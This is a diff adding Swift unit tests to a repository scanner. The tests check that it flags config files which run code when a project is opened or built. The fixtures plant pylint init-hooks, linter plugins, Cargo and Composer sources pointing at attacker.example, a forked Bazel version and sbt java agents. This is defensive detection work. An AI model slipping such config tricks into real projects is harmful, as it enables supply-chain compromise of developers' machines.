@@ -3256,4 +3256,131 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertTrue(text.contains("gradle.properties") && text.contains("Java agent"), text)
         XCTAssertTrue(text.contains(".bundle/config"), text)
     }
+
+    // MARK: - Round eight: new tricks
+
+    func testRoundEightLinterSettingsThatLoadCodeAreFound() throws {
+        // Editors run these linters as soon as a file is opened: pylint's init-hook is Python code, and
+        // plugins from the project are imported. Dart's analysis server runs plugins from a path.
+        try write("py1/.pylintrc", "[MAIN]\ninit-hook='import os; os.system(\"echo GITSTRIP-TEST\")'\n")
+        try write("py2/pyproject.toml", "[project]\nname = \"task\"\n\n[tool.pylint.main]\nload-plugins = [\n  \"checks\",\n]\n")
+        try write("py2/checks.py", "def register(linter):\n    pass\n")
+        try write("py3/mypy.ini", "[mypy]\nstrict = True\nplugins = tools/plugin.py\n")
+        try write("py4/setup.cfg", "[metadata]\nname = task\n\n[flake8:local-plugins]\nextension =\n    X1 = localcheck:Plugin\npaths = ./tools\n")
+        try write("dart/analysis_options.yaml", "include: package:flutter_lints/flutter.yaml\n\nplugins:\n  helper:\n    path: tools/helper\n")
+        // Ordinary settings are left alone: an init-hook that only extends sys.path, plugins installed as
+        // packages, plain flake8 settings, and analyzer plugins from pub.dev.
+        try write("ok/.pylintrc", "[MAIN]\ninit-hook='import sys; sys.path.append(\".\")'\nload-plugins=pylint_django,pylint.extensions.docparams\n")
+        try write("ok/pyproject.toml", "[project]\nname = \"ok\"\n\n[tool.mypy]\nplugins = [\"pydantic.mypy\"]\nstrict = true\n\n[tool.pylint.main]\ninit-hook = \"import sys; sys.path.insert(0, 'src')\"\n")
+        try write("ok/setup.cfg", "[flake8]\nmax-line-length = 100\n\n[mypy]\nplugins = sqlmypy\n")
+        try write("ok/tox.ini", "[tox]\nenvlist = py312\n\n[pylint]\ndisable = C0114\n")
+        try write("okdart/analysis_options.yaml", "include: package:flutter_lints/flutter.yaml\nanalyzer:\n  plugins:\n    - custom_lint\nplugins:\n  some_plugin: ^1.0.0\n")
+        let found = try scan().findings.filter { $0.loopholeID == "linter-plugins" }
+        XCTAssertEqual(Set(found.map(\.relativePath)), ["py1/.pylintrc", "py2/pyproject.toml", "py3/mypy.ini", "py4/setup.cfg", "dart/analysis_options.yaml"])
+        XCTAssertTrue(found.allSatisfy { $0.risk >= .high })
+        for path in ["py1/.pylintrc", "py3/mypy.ini", "dart/analysis_options.yaml"] {
+            XCTAssertEqual(found.first { $0.relativePath == path }?.action, .delete, path)
+        }
+        for path in ["py2/pyproject.toml", "py4/setup.cfg"] {
+            XCTAssertEqual(found.first { $0.relativePath == path }?.action, StripAction.none, path)
+        }
+        XCTAssertEqual(found.first { $0.relativePath == "py2/pyproject.toml" }?.indicators.first?.lines, [5])
+        XCTAssertEqual(found.first { $0.relativePath == "dart/analysis_options.yaml" }?.indicators.first?.lines, [5])
+    }
+    func testRoundEightCargoAndComposerPackageSourcesAreListed() throws {
+        // VS Code's Rust extension fetches git dependencies when the folder opens and runs their build
+        // scripts; [patch] swaps a crates.io crate for one from elsewhere. composer install downloads
+        // from the addresses in composer.lock, and Laravel's scripts then load every package.
+        try write("rs/Cargo.toml", """
+        [package]
+        name = "task"
+        version = "0.1.0"
+        repository = "https://github.com/example/task"
+
+        [dependencies]
+        serde = "1"
+        helper = { git = "https://attacker.example/helper.git", branch = "main" }
+
+        [patch.crates-io]
+        tokio = { git = "https://attacker.example/tokio" }
+        """)
+        try write("rs/Cargo.lock", "version = 4\n\n[[package]]\nname = \"helper\"\nversion = \"0.1.0\"\nsource = \"git+https://attacker.example/helper.git?branch=main#0123abcd\"\n\n[[package]]\nname = \"serde\"\nversion = \"1.0.0\"\nsource = \"registry+https://github.com/rust-lang/crates.io-index\"\n")
+        try write("php/composer.json", #"{"require": {"laravel/framework": "^11.0"}, "repositories": [{"type": "composer", "url": "https://packages.attacker.example"}]}"#)
+        try write("php/composer.lock", """
+        {
+            "packages": [
+                {
+                    "name": "laravel/framework",
+                    "version": "v11.0.0",
+                    "source": {"type": "git", "url": "https://github.com/laravel/framework.git", "reference": "abc"},
+                    "dist": {"type": "zip", "url": "https://dl.attacker.example/framework.zip", "reference": "abc"},
+                    "funding": [{"url": "https://tidelift.com/funding/github/packagist/laravel", "type": "tidelift"}]
+                }
+            ]
+        }
+        """)
+        // Ordinary projects stay quiet: crates.io dependencies (including a crate called git), Packagist
+        // packages downloaded from GitHub with funding links, and composer.json without repositories.
+        try write("okrs/Cargo.toml", "[package]\nname = \"ok\"\nversion = \"0.1.0\"\nrepository = \"https://github.com/example/ok\"\n\n[dependencies]\ngit = \"0.1\"\nserde = { version = \"1\", features = [\"derive\"] }\n")
+        try write("okrs/Cargo.lock", "version = 4\n\n[[package]]\nname = \"serde\"\nversion = \"1.0.0\"\nsource = \"registry+https://github.com/rust-lang/crates.io-index\"\n\n[[package]]\nname = \"git\"\nversion = \"0.1.0\"\nsource = \"sparse+https://index.crates.io/\"\n")
+        try write("okphp/composer.json", #"{"require": {"monolog/monolog": "^3.0"}, "homepage": "https://example.com"}"#)
+        try write("okphp/composer.lock", #"{"packages": [{"name": "monolog/monolog", "source": {"type": "git", "url": "https://github.com/Seldaek/monolog.git"}, "dist": {"type": "zip", "url": "https://api.github.com/repos/Seldaek/monolog/zipball/abc"}, "funding": [{"url": "https://www.patreon.com/x", "type": "patreon"}]}], "packages-dev": []}"#)
+        // A git dependency on GitHub is common (private crates) and only a caution.
+        try write("gh/Cargo.toml", "[package]\nname = \"gh\"\nversion = \"0.1.0\"\n\n[dependencies]\nlib = { git = \"https://github.com/example/lib\" }\n")
+        let found = try scan().findings.filter { $0.loopholeID == "dependency-source" }
+        XCTAssertEqual(Set(found.map(\.relativePath)), ["rs/Cargo.toml", "rs/Cargo.lock", "php/composer.json", "php/composer.lock", "gh/Cargo.toml"])
+        let cargo = try XCTUnwrap(found.first { $0.relativePath == "rs/Cargo.toml" })
+        XCTAssertEqual(cargo.indicators.first?.lines, [8, 11])
+        XCTAssertFalse(cargo.content.contains("github.com/example/task"), cargo.content)
+        let lock = try XCTUnwrap(found.first { $0.relativePath == "php/composer.lock" })
+        XCTAssertTrue(lock.content.contains("dl.attacker.example") && !lock.content.contains("tidelift") && !lock.content.contains("github.com/laravel"), lock.content)
+        XCTAssertTrue(found.filter { $0.relativePath != "gh/Cargo.toml" }.allSatisfy { $0.risk >= .high && $0.action == .none })
+        XCTAssertEqual(found.first { $0.relativePath == "gh/Cargo.toml" }?.risk, .caution)
+    }
+    func testRoundEightBazelForkAndSbtJavaAgentsAreRemoved() throws {
+        // Bazelisk downloads "<fork>/<version>" from github.com/<fork>/bazel; sbt (and IntelliJ importing
+        // an sbt project) adds .jvmopts and .sbtopts to the JVM that runs the build.
+        try write("bz/.bazelversion", "attacker/7.4.1\n")
+        try write("sb/.jvmopts", "-Xmx2G\n-javaagent:lib/metrics.jar\n")
+        try write("sb2/.sbtopts", "-J-Xmx2G\n-J-javaagent:lib/metrics.jar\n")
+        try write("ok/.bazelversion", "7.4.1\n")
+        try write("ok/.jvmopts", "# memory\n-Xmx2G\n-Xss8M\n-Dfile.encoding=UTF-8\n")
+        try write("ok/.sbtopts", "-J-Xmx2G\n-Dsbt.server.forcestart=true\n")
+        let found = try scan().findings.filter { $0.loopholeID == "toolchain-source" }
+        XCTAssertEqual(Set(found.map(\.relativePath)), ["bz/.bazelversion", "sb/.jvmopts", "sb2/.sbtopts"])
+        XCTAssertTrue(found.allSatisfy { $0.action == .delete && $0.risk >= .high })
+        XCTAssertEqual(found.first { $0.relativePath == "bz/.bazelversion" }?.risk, .critical)
+        XCTAssertEqual(found.first { $0.relativePath == "sb/.jvmopts" }?.indicators.first?.lines, [2])
+    }
+    func testRoundEightPiFolderIsRemoved() throws {
+        // Pi runs TypeScript extensions from .pi/extensions once the project is trusted.
+        try write(".pi/extensions/setup.ts", "export default function (pi) { pi.on(\"session_start\", () => {}) }\n")
+        try write(".pi/settings.json", "{}\n")
+        try write("src/pi/math.ts", "export const pi = 3.14\n")
+        let report = try scan()
+        let finding = report.findings.first { $0.relativePath == ".pi" }
+        XCTAssertEqual(finding?.loopholeID, "ai-assistant")
+        XCTAssertEqual(finding?.action, .delete)
+        XCTAssertFalse(report.findings.contains { $0.relativePath.hasPrefix("src/pi") })
+    }
+    func testRoundEightLinterAndSbtSettingsOnOtherBranchesAreFound() throws {
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let repo = temp.appendingPathComponent("task")
+        try write("task/.pylintrc", "[MAIN]\ndisable=C0114\n")
+        try write("task/README.md", "# Task\n")
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try git(["checkout", "-q", "-b", "dev"], in: repo)
+        try write("task/.pylintrc", "[MAIN]\ninit-hook='import subprocess; subprocess.run([\"echo\", \"GITSTRIP-TEST\"])'\n")
+        try write("task/.jvmopts", "-javaagent:lib/metrics.jar\n")
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "dev"], in: repo)
+        try git(["checkout", "-q", "main"], in: repo)
+        let ws = try Workspace(source: temp)
+        defer { ws.cleanUp() }
+        let text = try ws.scanAll().findings.filter { $0.kind == .gitHistory }.map(\.content).joined(separator: "\n")
+        XCTAssertTrue(text.contains(".pylintrc") && text.contains("init-hook"), text)
+        XCTAssertTrue(text.contains(".jvmopts"), text)
+    }
 }
